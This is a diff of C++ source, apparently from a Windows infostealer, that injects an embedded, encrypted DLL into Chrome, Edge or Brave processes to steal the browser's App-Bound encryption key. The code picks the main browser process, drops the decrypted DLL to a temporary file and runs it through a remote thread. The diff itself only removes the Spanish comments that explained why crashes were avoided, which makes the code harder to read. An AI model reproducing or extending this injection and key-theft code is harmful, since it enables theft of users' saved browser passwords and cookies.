@@ -1,4 +1,4 @@
-#include "inject.h"
+﻿#include "inject.h"
 #include "appbound.h"
 #include "fhandle.h"
 #include "../abdec/abarg.h"
@@ -25,7 +25,7 @@ static std::wstring ExeDir() {
     return (p == std::wstring::npos) ? L"" : s.substr(0, p);
 }
 
-// Blob cifrado generado en build (tools/enc_abdec.ps1 -> build/abdec_blob.cpp)
+
 extern const unsigned char kAbdec[];
 extern const unsigned kAbdecSize;
 
@@ -40,8 +40,8 @@ bool DecryptAbdec(const uint8_t* in, size_t n, std::vector<uint8_t>& out) {
     return n > 0;
 }
 
-// Extrae la DLL embebida (descifrada) a un .dll temporal unico.
-// Fallback: abdec.dll junto al exe (builds viejos / distribucion doble).
+
+
 static bool ExtractAbdec(std::wstring& dllPath, bool& isTemp) {
     dllPath.clear();
     isTemp = false;
@@ -233,10 +233,10 @@ static bool RemoteRun(HANDLE hp, const std::wstring& dllPath, HMODULE remoteBase
                     exited = true;
                     if (GetExitCodeThread(th, &ec)) ok = (ec == 1);
                 } else {
-                    // NUNCA TerminateThread dentro de Chrome: deja locks del heap/COM
-                    // tomados y tumba el proceso (el "crashea el navegador").
-                    // Se abandona el hilo (leak) y se prueba con otro PID sin
-                    // liberar la DLL en este proceso.
+
+
+
+
                     ec = 0xFFFFFFFF;
                     ok = false;
                 }
@@ -460,8 +460,8 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
         if (c >= 'A' && c <= 'Z') c = (char)(c + 32);
         if (c == '/') c = '\\';
     }
-    // El nombre puede ser "edge" pero tambien "reg-microsoft-edge" o
-    // "scan-microsoft edge": detectar familia por ruta + nombre.
+
+
     bool isEdge = ln.find("edge") != std::string::npos || lp.find("\\edge\\") != std::string::npos
                || lp.find("edge\\user data") != std::string::npos;
     bool brave = ln.find("brave") != std::string::npos || lp.find("brave") != std::string::npos;
@@ -489,10 +489,10 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
     wc.exe = proc;
     EnumWindows(WinCb, (LPARAM)&wc);
     FindPids(proc, pids);
-    // Orden seguro: primero procesos con ventana visible (suelen ser el
-    // browser principal, no sandboxed renderers), y dentro de cada grupo
-    // primero el proceso cuya madre NO es el mismo exe (el browser real).
-    // Inyectar en un renderer/GPU sandboxed es lo que tumbaba el navegador.
+
+
+
+
     std::vector<DWORD> winFirst;
     for (auto p : wc.pids) winFirst.push_back(p);
     for (auto p : pids) {
@@ -506,7 +506,7 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
         if (!seen) winFirst.push_back(p);
     }
     pids = winFirst;
-    // Mapa padre->hijo para detectar el proceso principal.
+
     std::vector<DWORD> parents;
     parents.reserve(pids.size());
     {
@@ -514,7 +514,7 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
         if (s != INVALID_HANDLE_VALUE) {
             PROCESSENTRY32W pe;
             pe.dwSize = sizeof(pe);
-            // parentPid por pid
+
             std::vector<std::pair<DWORD, DWORD>> tree;
             if (Process32FirstW(s, &pe)) {
                 do {
@@ -522,7 +522,7 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
                 } while (Process32NextW(s, &pe));
             }
             CloseHandle(s);
-            // esMain = ningun otro proceso del mismo exe es su padre
+
             std::vector<DWORD> withWin, mains, rest;
             for (DWORD p : pids) {
                 DWORD par = 0;
@@ -536,12 +536,12 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
                 if (par) {
                     for (auto& t : tree) {
                         if (t.first == par) {
-                            // buscar nombre del padre: re-abrir snapshot entry
+
                             break;
                         }
                     }
-                    // Heuristica barata: el padre suele tener PID menor y estar
-                    // en la misma lista de pids del mismo exe.
+
+
                     for (DWORD q : pids) {
                         if (q == par) {
                             parentSame = true;
@@ -564,11 +564,11 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
             for (auto p : withWin) ordered.push_back(p);
             for (auto p : mains) ordered.push_back(p);
             for (auto p : rest) {
-                // renderers al final; solo como ultimo recurso
+
                 if (ordered.size() >= 6) break;
                 ordered.push_back(p);
             }
-            // conservar pids no clasificados
+
             for (auto p : pids) {
                 bool seen = false;
                 for (auto q : ordered) {
@@ -680,8 +680,8 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
                     CloseHandle(hf);
                 }
             }
-            // Solo liberar si el hilo remoto termino. Si hubo timeout, la DLL
-            // sigue en uso por el hilo colgado: liberarla = crash seguro.
+
+
             if (exited) RemoteFree(hp, rb);
         }
         CloseHandle(hp);
